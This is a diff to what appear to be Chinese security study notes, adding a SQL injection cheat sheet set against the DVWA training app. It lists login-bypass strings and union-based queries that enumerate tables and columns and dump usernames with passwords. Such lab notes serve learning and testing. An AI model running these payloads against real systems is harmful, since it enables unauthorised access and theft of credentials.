@@ -95,3 +95,32 @@ Prompt：
 请按以下格式输出：漏洞标题、漏洞详情、复现步骤、修复建议。语言专业简洁。
 ```
 
+=====================================================================
+
+SQLi  (SQL Injection ； sql注入专题）：
+
+# 设: 有一系统的输入框完全不防御SQLi, 那么可以有哪些操作
+
+## 1 万能密码
+admin' --
+
+## 2 万能用户名密码
+' or 1=1 --
+
+## 3 所有用户名密码
+1' union select user,password from users --
+
+## 4 得到数据库名到数据库用户名
+-1' union select database() , user() #
+
+## 5 导出所有表名
+设从4 得出的数据库名为  dvwa
+-1' union select table_name,2 from information_schema.tables where table_schema='dvwa' #
+
+## 6 导出字段名
+设从5得出的一个表名为users
+-1' union select column_name, 2 from information_schema.columns where table_name='users' #
+
+## 7 导出表中所有需要的字段，比如user,password
+-1' union select concat(user,':',password),2 from users #
+
